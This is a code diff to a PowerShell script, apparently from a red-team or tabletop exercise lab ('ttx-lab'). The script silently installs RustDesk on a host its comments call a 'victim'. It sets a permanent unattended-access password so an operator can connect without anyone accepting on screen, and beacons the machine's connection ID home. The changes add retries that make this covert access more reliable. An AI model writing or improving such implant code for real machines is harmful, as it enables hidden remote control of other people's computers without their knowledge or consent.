@@ -11,22 +11,16 @@ $File  = "$env:PUBLIC\rustdesk-host.exe"
 $Check = 'rustdesk'
 $Desc  = 'RustDesk host (silent)'
 
-# Deployment settings - edit these per deployment:
+# Source defaults; prepare.py injects RUSTDESK_PASSWORD into the served copy:
 #   ConfigString : encrypted config string from a RustDesk Server Pro console
 #                 (rustdesk.com/docs -> Client -> Configuring RustDesk).
 #                 Leave empty to use the public RustDesk servers.
 #   Password     : permanent unattended-access password. Set after install;
 #                 the machine's connection ID is then sent home via beacon -
 #                 you connect with <ID> + this password from your RustDesk
-#                 client (see README: "Connecting to a RustDesk victim").
+#                 client (see the README exercise steps).
 $ConfigString = ''
-$Password     = 'ttx-lab'      # CHANGE ME per deployment
-
-# Locate the installed binary (the installer copies itself into
-# Program Files as part of --silent-install); fall back to the download
-$RdExe = "$env:ProgramFiles\RustDesk\rustdesk.exe"
-if (-not (Test-Path $RdExe)) { $RdExe = "${env:ProgramFiles(x86)}\RustDesk\rustdesk.exe" }
-if (-not (Test-Path $RdExe)) { $RdExe = $File }
+$Password     = 'ttx-lab'      # source template; served copy uses RUSTDESK_PASSWORD
 
 # Already running (e.g. a reused victim)? Skip the install but STILL
 # re-arm the password + report the ID below - reused victims must stay
@@ -73,27 +67,62 @@ if ($WasRunning) {
 
 # ---- arm + report (fresh installs AND already-running machines) ----------
 
+# Resolve the installed binary AFTER the install. On a fresh host it does not
+# exist when this script starts; the downloaded bootstrap EXE prints extraction
+# messages along with --get-id output and is less reliable for CLI commands.
+$RdExe = @("$env:ProgramFiles\RustDesk\rustdesk.exe", "${env:ProgramFiles(x86)}\RustDesk\rustdesk.exe") |
+         Where-Object { Test-Path $_ } | Select-Object -First 1
+if (-not $RdExe) {
+  $RdExe = $File
+  Add-Content $Log "$(Get-Date -f s)  installed RustDesk EXE not found; using downloaded EXE"
+}
+
 # Set the permanent unattended-access password so the operator can connect
-# without anyone clicking "accept" on the victim screen
+# without anyone clicking "accept" on the victim screen.
+# RustDesk's service may not be ready right after install, so retry a few
+# times before giving up.
 if ($Password) {
-  Start-Process $RdExe -ArgumentList '--password', $Password -WindowStyle Hidden -Wait
-  Beacon 'rustdesk-password-set'
-  Add-Content $Log "$(Get-Date -f s)  permanent unattended password set"
+  $PwSet = $false
+  for ($attempt = 0; $attempt -lt 6; $attempt++) {
+    if ($attempt -gt 0) { Start-Sleep -Seconds 10 }
+    $PasswordOutput = (& $RdExe --password $Password 2>&1 | Out-String).Trim()
+    $PasswordExitCode = $LASTEXITCODE
+    $PasswordConfirmed = $PasswordOutput -split "[`r`n]+" |
+                         Where-Object { $_.Trim() -eq 'Done!' } | Select-Object -First 1
+    if ($PasswordExitCode -eq 0 -and $PasswordConfirmed) {
+      Beacon 'rustdesk-password-set'
+      Add-Content $Log "$(Get-Date -f s)  permanent unattended password confirmed by RustDesk"
+      $PwSet = $true
+      break
+    } elseif ($PasswordExitCode -eq 0 -and -not $PasswordOutput) {
+      Beacon 'rustdesk-password-unverified'
+      Add-Content $Log "$(Get-Date -f s)  permanent password command returned silently; verify with a connection"
+      $PwSet = $true
+      break
+    }
+    Add-Content $Log "$(Get-Date -f s)  password attempt $($attempt+1)/6 failed, retrying in 10s"
+  }
+  if (-not $PwSet) {
+    Beacon 'rustdesk-password-failed'
+    Add-Content $Log "$(Get-Date -f s)  ERROR: RustDesk did not accept the password after 6 attempts"
+  }
 }
 
 # Fetch the machine's connection ID and BEACON IT HOME - this is how the
 # operator learns which ID to connect to:
 #   docker logs ttx-lab | grep rustdesk-id
 $Id = ''
-for ($i = 0; $i -lt 12; $i++) {
-  $Id = (& $RdExe --get-id 2>$null | Out-String).Trim()
-  if ($Id -match '^\d+$') { break }
+for ($i = 0; $i -lt 24; $i++) {
+  $IdOutput = (& $RdExe --get-id 2>&1 | Out-String)
+  $IdLine = $IdOutput -split "[`r`n]+" |
+            Where-Object { $_ -match '^\s*\d{6,}\s*$' } | Select-Object -Last 1
+  if ($IdLine) { $Id = $IdLine.Trim(); break }
   Start-Sleep -Seconds 5
 }
-if ($Id -match '^\d+$') {
+if ($Id) {
   Beacon "rustdesk-id-$Id"
   Add-Content $Log "$(Get-Date -f s)  connection ID: $Id (connect with it + the password)"
 } else {
   Beacon 'rustdesk-id-unknown'
-  Add-Content $Log "$(Get-Date -f s)  could not read connection ID"
+  Add-Content $Log "$(Get-Date -f s)  could not read connection ID after 2 min"
 }
